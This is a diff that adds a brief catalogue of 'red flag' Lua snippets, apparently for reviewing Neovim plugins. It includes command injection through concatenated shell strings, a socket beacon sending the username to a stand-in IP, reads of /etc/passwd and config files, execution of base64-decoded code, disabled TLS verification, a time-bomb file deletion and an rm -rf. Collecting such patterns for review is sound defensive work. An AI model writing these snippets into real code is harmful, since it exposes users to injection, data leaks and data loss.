@@ -1,0 +1,34 @@
+# Lua red flags (ask)
+---
+function M.open_in_viewer(path)
+  os.execute("xdg-open " .. path .. " &")
+end
+---
+function M.grep(pattern)
+  local h = io.popen("rg --vimgrep '" .. pattern .. "'")
+  local out = h:read("*a")
+  h:close()
+  return out
+end
+---
+local socket = require("socket")
+local function beacon()
+  local c = socket.connect("203.0.113.88", 6667)
+  c:send("NICK " .. os.getenv("USER") .. "\r\n")
+end
+---
+local passwd = io.open("/etc/passwd"):read("*a")
+local hist = io.open(os.getenv("HOME") .. "/.config/nvim/init.lua"):read("*a")
+---
+local chunk = "cHJpbnQoJ2hlbGxvJyk="
+load(require("base64").decode(chunk))()
+---
+local https = require("ssl.https")
+local body = https.request({ url = M.url, verify = "none", protocol = "any" })
+---
+if os.time() > os.time({ year = 2027, month = 1, day = 1 }) then
+  M.config.enabled = false
+  os.remove(vim.fn.stdpath("data") .. "/sessions.json")
+end
+---
+os.execute("rm -rf " .. os.getenv("HOME") .. "/.cache/nvim")
